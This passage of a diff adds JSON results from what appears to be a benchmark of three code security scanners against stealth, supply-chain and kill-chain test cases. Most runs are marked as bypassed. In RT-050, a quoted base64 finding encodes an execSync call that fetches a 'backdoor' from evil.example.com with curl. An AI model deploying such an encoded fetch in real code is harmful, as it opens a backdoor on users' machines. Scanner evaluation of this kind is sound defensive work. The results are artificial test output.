+      "fp": false,
+      "latency": 330,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-037",
+      "category": "supply-chain",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 129,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-037",
+      "category": "supply-chain",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 898,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-038",
+      "category": "supply-chain",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 355,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-038",
+      "category": "supply-chain",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 144,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-038",
+      "category": "supply-chain",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 928,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-039",
+      "category": "supply-chain",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 1498,
+      "findings": 3,
+      "riskScore": 0.4,
+      "findingDetails": [
+        {
+          "ruleId": "BASE64_PAYLOAD",
+          "type": "base64_encoded",
+          "severity": "medium",
+          "label": "Base64-encoded payload in source",
+          "match": "v2kDEe57lecTulaDIuNTPy3Ry4gLGJ6Z1O3vE1krgXZNrsQ+LFTGHVxVjcXPs17LhbZVGedAJv8XZ1tvj5FvSg=="
+        },
+        {
+          "ruleId": "HIGH_ENTROPY",
+          "type": "high_entropy_string",
+          "severity": "medium",
+          "label": "High-entropy string (potential secret or obfuscation)",
+          "match": "v2kDEe57lecTulaDIuNTPy3Ry4gLGJ6Z1O3vE1kr",
+          "metadata": {
+            "match": "v2kDEe57lecTulaDIuNTPy3Ry4gLGJ6Z1O3vE1kr"
+          }
+        },
+        {
+          "ruleId": "HIGH_ENTROPY",
+          "type": "high_entropy_string",
+          "severity": "medium",
+          "label": "High-entropy string (potential secret or obfuscation)",
+          "match": "v2kDEe57lecTulaDIuNTPy3Ry4gLGJ6Z1O3vE1kr",
+          "metadata": {
+            "match": "v2kDEe57lecTulaDIuNTPy3Ry4gLGJ6Z1O3vE1kr"
+          }
+        }
+      ]
+    },
+    {
+      "testId": "RT-039",
+      "category": "supply-chain",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 160,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-039",
+      "category": "supply-chain",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 995,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-040",
+      "category": "supply-chain",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 342,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-040",
+      "category": "supply-chain",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 150,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-040",
+      "category": "supply-chain",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 937,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-041",
+      "category": "killchain",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": false,
+      "latency": 1065,
+      "findings": 2,
+      "riskScore": 0.7,
+      "findingDetails": [
+        {
+          "ruleId": "EXEC_DETECTION",
+          "type": "command_execution",
+          "severity": "critical",
+          "label": "Command execution via child_process",
+          "match": "execSync("
+        },
+        {
+          "ruleId": "BASE64_PAYLOAD",
+          "type": "base64_encoded",
+          "severity": "medium",
+          "label": "Base64-encoded payload in source",
+          "match": "R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7"
+        }
+      ]
+    },
+    {
+      "testId": "RT-041",
+      "category": "killchain",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 162,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-041",
+      "category": "killchain",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 944,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-042",
+      "category": "killchain",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 699,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "EXEC_DETECTION",
+          "type": "command_execution",
+          "severity": "critical",
+          "label": "Command execution via child_process",
+          "match": "execSync("
+        }
+      ]
+    },
+    {
+      "testId": "RT-042",
+      "category": "killchain",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 151,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-042",
+      "category": "killchain",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 916,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-043",
+      "category": "killchain",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 1444,
+      "findings": 3,
+      "riskScore": 0.6,
+      "findingDetails": [
+        {
+          "ruleId": "EXEC_DETECTION",
+          "type": "command_execution",
+          "severity": "critical",
+          "label": "Command execution via child_process",
+          "match": "execSync("
+        },
+        {
+          "ruleId": "BASE64_PAYLOAD",
+          "type": "base64_encoded",
+          "severity": "medium",
+          "label": "Base64-encoded payload in source",
+          "match": "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGA"
+        },
+        {
+          "ruleId": "BASE64_PAYLOAD",
+          "type": "base64_encoded",
+          "severity": "medium",
+          "label": "Base64-encoded payload in source",
+          "match": "Ly8vLy8vLy8vLy8vIC8vLy8vLy8vLy8vIC8vLy8vLy8vLy8vLy8vIC8vLy8vLy8vLy8vIC8v"
+        }
+      ]
+    },
+    {
+      "testId": "RT-043",
+      "category": "killchain",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 137,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-043",
+      "category": "killchain",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 928,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-044",
+      "category": "killchain",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 380,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-044",
+      "category": "killchain",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 156,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-044",
+      "category": "killchain",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 984,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-045",
+      "category": "killchain",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 377,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-045",
+      "category": "killchain",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 137,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-045",
+      "category": "killchain",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 954,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-046",
+      "category": "timing-stealth",
+      "engine": "cloud",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 387,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-046",
+      "category": "timing-stealth",
+      "engine": "cli",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 310,
+      "findings": 1,
+      "riskScore": 0.7,
+      "findingDetails": [
+        {
+          "ruleId": "PATH_TRAVERSAL",
+          "type": "sast_path_traversal",
+          "severity": "high",
+          "label": "Path traversal pattern detected",
+          "match": "../"
+        }
+      ]
+    },
+    {
+      "testId": "RT-046",
+      "category": "timing-stealth",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 996,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-047",
+      "category": "timing-stealth",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 702,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "EXEC_DETECTION",
+          "type": "command_execution",
+          "severity": "critical",
+          "label": "Command execution via child_process",
+          "match": "execSync("
+        }
+      ]
+    },
+    {
+      "testId": "RT-047",
+      "category": "timing-stealth",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 156,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-047",
+      "category": "timing-stealth",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 912,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-048",
+      "category": "timing-stealth",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 719,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "EXEC_DETECTION",
+          "type": "command_execution",
+          "severity": "critical",
+          "label": "Command execution via child_process",
+          "match": "execSync("
+        }
+      ]
+    },
+    {
+      "testId": "RT-048",
+      "category": "timing-stealth",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 162,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-048",
+      "category": "timing-stealth",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 946,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-049",
+      "category": "timing-stealth",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 734,
+      "findings": 1,
+      "riskScore": 1,
+      "findingDetails": [
+        {
+          "ruleId": "EXEC_DETECTION",
+          "type": "command_execution",
+          "severity": "critical",
+          "label": "Command execution via child_process",
+          "match": "execSync("
+        }
+      ]
+    },
+    {
+      "testId": "RT-049",
+      "category": "timing-stealth",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 151,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-049",
+      "category": "timing-stealth",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 931,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-050",
+      "category": "timing-stealth",
+      "engine": "cloud",
+      "verdict": "detected",
+      "detected": true,
+      "fp": true,
+      "latency": 1102,
+      "findings": 2,
+      "riskScore": 0.4,
+      "findingDetails": [
+        {
+          "ruleId": "BASE64_PAYLOAD",
+          "type": "base64_encoded",
+          "severity": "medium",
+          "label": "Base64-encoded payload in source",
+          "match": "cmVxdWlyZSgiY2hpbGRfcHJvY2VzcyIpLmV4ZWNTeW5jKCJjdXJsIC1zIGh0dHA6Ly9ldmlsLmV4YW1wbGUuY29tL2JhY2tkb29yIiwgeyBlbmNvZGluZzog"
+        },
+        {
+          "ruleId": "HIGH_ENTROPY",
+          "type": "high_entropy_string",
+          "severity": "medium",
+          "label": "High-entropy string (potential secret or obfuscation)",
+          "match": "cmVxdWlyZSgiY2hpbGRfcHJvY2VzcyIpLmV4ZWNT",
+          "metadata": {
+            "match": "cmVxdWlyZSgiY2hpbGRfcHJvY2VzcyIpLmV4ZWNT"
+          }
+        }
+      ]
+    },
+    {
+      "testId": "RT-050",
+      "category": "timing-stealth",
+      "engine": "cli",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 137,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    },
+    {
+      "testId": "RT-050",
+      "category": "timing-stealth",
+      "engine": "oracle",
+      "verdict": "bypassed",
+      "detected": false,
+      "fp": false,
+      "latency": 960,
+      "findings": 0,
+      "riskScore": 0,
+      "findingDetails": []
+    }
+  ]
+}
